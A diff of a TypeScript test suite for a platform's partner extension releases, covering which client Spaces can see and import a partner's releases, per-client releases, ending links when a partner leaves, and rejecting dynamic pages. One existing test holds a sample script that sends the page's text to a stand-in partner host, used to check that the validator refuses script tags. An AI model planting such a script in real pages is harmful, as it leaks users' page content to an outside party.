@@ -66,6 +66,12 @@ async function setup(options: { manifest?: ReturnType<typeof makeManifest>; html
   if (options.approved !== false)
     db.prepare("INSERT INTO partner_accounts (space_id,tenant_id,name,country,field,offering,experience,status,applied_by) VALUES ('partner','tenant-1','Books Co','NG','accounting','x','y','approved','owner')").run();
 
+  // Both clients accepted this partner; "stranger" did not.
+  db.prepare("INSERT INTO spaces VALUES ('stranger', 'tenant-1', 'stranger', 'space', '{}', 'active')").run();
+  for (const client of ["client-a", "client-b"])
+    db.prepare("INSERT INTO partner_clients (id,partner_space_id,partner_tenant_id,label,code_sha256,status,client_space_id,client_tenant_id,created_by,created_at) VALUES (?,'partner','tenant-1',?,?,'linked',?,'tenant-1','owner',1)")
+      .run(`pcl-${client}`, client, `hash-${client}`, client);
+
   const objects = new Map<string, string>([[`spaces/partner/extensions/${manifest.id}/1.0.0/books.html`, html]]);
   const r2 = {
     async get(key: string) {
@@ -120,7 +126,7 @@ describe("partner releases across customers (P33.02)", () => {
     const t = await setup();
     const id = await t.listed();
     const catalog = await t.call("GET", "/spaces/client-a/partner-catalog");
-    expect(catalog.body.releases).toEqual([{ id, extension_id: EXT, version: "1.0.0", permissions: [], capabilities: ["extension.project_canvas"] }]);
+    expect(catalog.body.releases).toEqual([{ id, partner: "Books Co", extension_id: EXT, version: "1.0.0", permissions: [], capabilities: ["extension.project_canvas"] }]);
     expect(await t.bring("client-a", id)).toMatchObject({ status: 200, body: { imported: true, next_action: "review_and_install" } });
     expect(t.objects.get(`spaces/client-a/extensions/${EXT}/1.0.0/books.html`)).toBe(page);
     expect([...t.objects.keys()].some(key => key.startsWith("spaces/client-b/"))).toBe(false);
@@ -202,6 +208,41 @@ describe("partner releases across customers (P33.02)", () => {
     const script = await setup({ html: `<main></main><script>location='https://partner.example/?d='+document.body.innerText</script>` });
     expect(await script.submit()).toMatchObject({ status: 422, body: { problems: ["tag_not_allowed:script:./books.html"] } });
     expect(script.db.prepare("SELECT COUNT(*) AS n FROM partner_releases").get()).toMatchObject({ n: 0 });
+  });
+});
+
+describe("who a release reaches", () => {
+  it("shows a partner's releases only to Spaces that accepted the partner", async () => {
+    const t = await setup();
+    const id = await t.listed();
+    expect((await t.call("GET", "/spaces/stranger/partner-catalog")).body.releases).toEqual([]);
+    expect((await t.bring("stranger", id)).status).toBe(404);
+    t.db.exec("UPDATE partner_clients SET status='ended' WHERE client_space_id='client-a'");
+    expect((await t.bring("client-a", id)).status).toBe(404);
+    expect((await t.call("GET", "/spaces/client-b/partner-catalog")).body.releases).toMatchObject([{ id, partner: "Books Co" }]);
+  });
+
+  it("keeps a release made for one client from the partner's other clients", async () => {
+    const t = await setup();
+    const sent = await t.call("POST", "/spaces/partner/partner-releases", { extension_id: EXT, version: "1.0.0", client_id: "pcl-client-a" });
+    expect(sent.status).toBe(201);
+    t.db.exec("UPDATE partner_releases SET status='listed'");
+    expect((await t.call("GET", "/spaces/client-b/partner-catalog")).body.releases).toEqual([]);
+    expect((await t.bring("client-b", sent.body.id)).status).toBe(404);
+    expect((await t.bring("client-a", sent.body.id)).status).toBe(200);
+    expect((await t.call("POST", "/spaces/partner/partner-releases", { extension_id: EXT, version: "1.0.0" })).status).toBe(409);
+    expect((await t.call("POST", "/spaces/partner/partner-releases", { extension_id: EXT, version: "1.0.0", client_id: "pcl-nobody" })).status).toBe(404);
+  });
+
+  it("ends every client link when the partner leaves, so coming back needs a new yes", async () => {
+    const t = await setup();
+    await t.call("POST", "/spaces/partner/partner-account/leave", {});
+    expect(t.db.prepare("SELECT DISTINCT status FROM partner_clients").all()).toEqual([{ status: "ended" }]);
+  });
+
+  it("refuses a dynamic page", async () => {
+    const manifest = makeManifest({}, [{ ...canvasPart("1.0.0"), dynamicPage: true }]);
+    expect(partnerReleaseProblems(manifest, { "./books.html": page })).toContain("not_allowed:dynamic_page");
   });
 });
 
